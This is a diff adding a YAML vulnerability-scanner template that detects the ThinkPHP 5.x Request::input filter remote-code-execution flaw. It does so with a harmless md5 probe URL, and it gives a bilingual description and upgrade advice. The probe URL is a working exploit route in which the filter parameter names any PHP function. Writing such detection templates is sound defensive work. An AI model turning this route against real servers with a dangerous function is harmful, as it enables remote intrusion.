@@ -1,0 +1,66 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv-tp-request-input-rce
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/index.php?s=index/\think\Request/input&filter=md5&data=2333'
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: 调用 \think\Request 的 input 方法，filter 参数任意函数调用
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: f7e0b956540676a129760a3eae309294
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 90
+Author: TestSecScan
+CweId: CWE-94
+CvssScore: '9.8'
+Fingerprint: ThinkPHP
+Lang:
+  - php
+Tags:
+  - rce
+  - thinkphp
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: ThinkPHP Request/input filter 任意函数调用（MD5 回显）
+    Description: |
+      ThinkPHP 5.x 的 \think\Request::input 允许通过 filter 参数指定任意函数处理 data 参数，
+      路由可直接定位到该方法，导致远程代码执行（与 invokefunction 同根因的兄弟向量）。
+      判定依据（**强特征回显**）：filter=md5&data=2333，漏洞实例响应体出现
+      md5(2333)=f7e0b956540676a129760a3eae309294。
+      已知边界：只做 md5 无害求值；invokefunction 主向量由全局池 CVE-2019-9082 模板覆盖，
+      本模板是其补充向量，二者互不冲突。
+    Solution: |
+      升级 ThinkPHP 至官方修复版本；禁止外部路由直达框架内部类方法。
+  en:
+    Name: ThinkPHP Request/input filter Arbitrary Function Call (MD5 Echo)
+    Description: |
+      ThinkPHP 5.x \think\Request::input accepts an arbitrary function via the filter
+      parameter applied to data; the router can target the method directly, leading to RCE
+      (sibling vector of the invokefunction flaw).
+      Detection (strong evidence): filter=md5&data=2333 echoes
+      f7e0b956540676a129760a3eae309294 on vulnerable instances.
+      Known limits: harmless md5 evaluation only; the primary invokefunction vector is
+      covered by the existing CVE-2019-9082 template — this is a complementary vector.
+    Solution: |
+      Upgrade ThinkPHP to the patched version; forbid external routing to framework
+      internal class methods.
